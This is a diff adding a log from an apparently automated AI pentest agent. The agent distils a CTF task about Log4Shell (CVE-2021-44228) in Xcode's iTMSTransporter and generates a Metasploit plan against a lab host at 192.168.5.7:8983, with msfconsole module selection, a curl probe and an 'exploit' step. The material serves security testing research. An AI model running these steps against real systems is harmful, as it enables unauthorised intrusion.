@@ -1,0 +1,134 @@
+2026-08-08 12:45:38,920 - INFO     - Initializing Pinecone-backed MetaBuffer...
+2026-08-08 12:45:39,303 - INFO     - Loaded knowledge base TOC with 1 entries.
+2026-08-08 12:45:41,057 - INFO     - Pinecone index 'autopentest' already exists.
+2026-08-08 12:45:42,445 - INFO     - Connected to Pinecone index 'autopentest'. Stats: {'_response_info': {'raw_headers': {'connection': 'keep-alive',
+                                    'content-length': '233',
+                                    'content-type': 'application/json',
+                                    'date': 'Sat, 08 Aug 2026 05:45:38 GMT',
+                                    'grpc-status': '0',
+                                    'server': 'envoy',
+                                    'x-envoy-upstream-service-time': '5',
+                                    'x-pinecone-request-latency-ms': '5',
+                                    'x-pinecone-response-duration-ms': '6'}},
+ 'dimension': 3072,
+ 'index_fullness': 0.0,
+ 'memoryFullness': 0.0,
+ 'metric': 'cosine',
+ 'namespaces': {'pentest-knowledge-base': {'vector_count': 4587},
+                'tool_usage': {'vector_count': 2593}},
+ 'storageFullness': 0.0,
+ 'total_vector_count': 7180,
+ 'vector_type': 'dense'}
+2026-08-08 12:45:42,447 - WARNING  - Namespace 'bot-meta-buffer' is empty. Populating with initial thought-templates...
+2026-08-08 12:45:42,448 - WARNING  - 'detection_thought_base.txt' is empty, skipping population.
+2026-08-08 12:45:42,448 - INFO     - Step 1: Problem Distillation
+2026-08-08 12:45:44,915 - INFO     - Distilled information: ---
+
+**Distilled Information:**
+
+1. **Key information:**
+   - **CVE ID:** CVE-2021-44228 (Log4Shell / Apache Log4j2 RCE)
+   - **CWE ID:** CWE-502 (Deserialization of Untrusted Data)
+   - **Product:** Apple Xcode (utilizing vulnerable Java components / Apache Log4j2)
+   - **Affected Versions:** Up to 13.2.1 (specifically 13.2.0, 13.2.1)
+   - **Vulnerable Component:** `iTMSTransporter` / Apache Log4j2
+   - **Target IP:** 192.168.5.7 (Specific host within the network 192.168.5.0/24)
+   - **Port:** 8983
+   - **Attacker Machine:** Kali Linux (with `msfconsole` available)
+   - **Expected Output:** CTF Flag via Metasploit output upon successful scan and exploitation.
+
+2. **Restriction:**
+   - **Objective:** Discover, inspect, scan, and exploit the vulnerable target machine to retrieve the CTF flag.
+   - **Constraints & Environment Rules:** 
+     - Target host is explicitly defined at `192.168.5.7` on port `8983`.
+     - Interaction must occur via direct service inspection and Metasploit Framework (`msfconsole`) from the Kali machine.
+     - Correct configuration of the exploit module is required.
+     - Commands executed outside `msfconsole` require exiting the Metasploit interface first using the `exit` command.
+     - Authentication requirements: None explicitly specified (typical unauthenticated RCE via JNDI injection).
+
+3. **Distilled task:**
+   - **Meta Problem:** "Develop a detection, verification, and exploitation strategy for remote code execution (RCE) vulnerabilities stemming from insecure deserialization / logging mechanisms (CWE-502 / Log4j) in enterprise software components (e.g., Apache Log4j2 in Apple Xcode) that can handle variations in target environments, ports, and network ranges (e.g., 192.168.5.0/24). The strategy should integrate network discovery, service inspection, Metasploit module configuration, and automated flag retrieval for similar software supply chain vulnerabilities."
+2026-08-08 12:45:44,915 - INFO     - Step 2: Buffer Retrieve - Three-tier retrieval strategy
+2026-08-08 12:45:44,915 - INFO     - Tier 1: Searching for exact CVE-ID match: CVE-2021-44228
+2026-08-08 12:45:46,737 - INFO     - ✗ Tier 1 FAILED: No CVE-ID match for CVE-2021-44228
+2026-08-08 12:45:46,738 - INFO     - Tier 2: Search Agent for CVE-2021-44228
+2026-08-08 12:46:07,632 - INFO     - ✓ Tier 2 SUCCESS: Search Agent produced 1 template(s); using the highest-scored one.
+2026-08-08 12:46:07,632 - INFO     - Using distilled template directly from search_agent (no re-summarize).
+2026-08-08 12:46:07,632 - INFO     - Retrieved template from search_agent, template_id: None
+2026-08-08 12:46:07,632 - INFO     - Step 3: Reasoner Instantiation
+2026-08-08 12:46:10,202 - INFO     - Generated plan: ```json
+{
+  "cve_id": "CVE-2021-44228",
+  "task_summary": "Exploit the Log4Shell vulnerability on the target using msfconsole to retrieve the CTF flag",
+  "detection_context": {
+    "target_info": "192.168.5.7:8983",
+    "vulnerable_component": "Apache Log4j2 / iTMSTransporter",
+    "detection_principle": "Use msfconsole interactively to search for and execute the matching Log4Shell exploit/scanner module"
+  },
+  "instructions": [
+    {
+      "step": 1,
+      "phase": "exploitation",
+      "action": "Launch msfconsole",
+      "tool": "msfconsole",
+      "details": "msfconsole"
+    },
+    {
+      "step": 2,
+      "phase": "exploitation",
+      "action": "Search for a module by CVE",
+      "tool": "msfconsole",
+      "details": "search cve:2021-44228"
+    },
+    {
+      "step": 3,
+      "phase": "exploitation",
+      "action": "Select appropriate module from search results",
+      "tool": "msfconsole",
+      "details": "use auxiliary/scanner/http/cve_2021_44228_log4shell"
+    },
+    {
+      "step": 4,
+      "phase": "exploitation",
+      "action": "Check required options and available parameters",
+      "tool": "msfconsole",
+      "details": "show options"
+    },
+    {
+      "step": 5,
+      "phase": "exploitation",
+      "action": "Configure target host",
+      "tool": "msfconsole",
+      "details": "set RHOSTS 192.168.5.7"
+    },
+    {
+      "step": 6,
+      "phase": "exploitation",
+      "action": "Set target port",
+      "tool": "msfconsole",
+      "details": "set RPORT 8983"
+    },
+    {
+      "step": 7,
+      "phase": "exploitation",
+      "action": "Probe the app with curl for the real endpoint, then set TARGETURI to it",
+      "tool": "curl",
+      "details": "curl -I http://192.168.5.7:8983/"
+    },
+    {
+      "step": 8,
+      "phase": "exploitation",
+      "action": "Configure TARGETURI in msfconsole based on probe results",
+      "tool": "msfconsole",
+      "details": "set TARGETURI /"
+    },
+    {
+      "step": 9,
+      "phase": "exploitation",
+      "action": "Execute exploit / scanner",
+      "tool": "msfconsole",
+      "details": "exploit"
+    }
+  ]
+}
+```
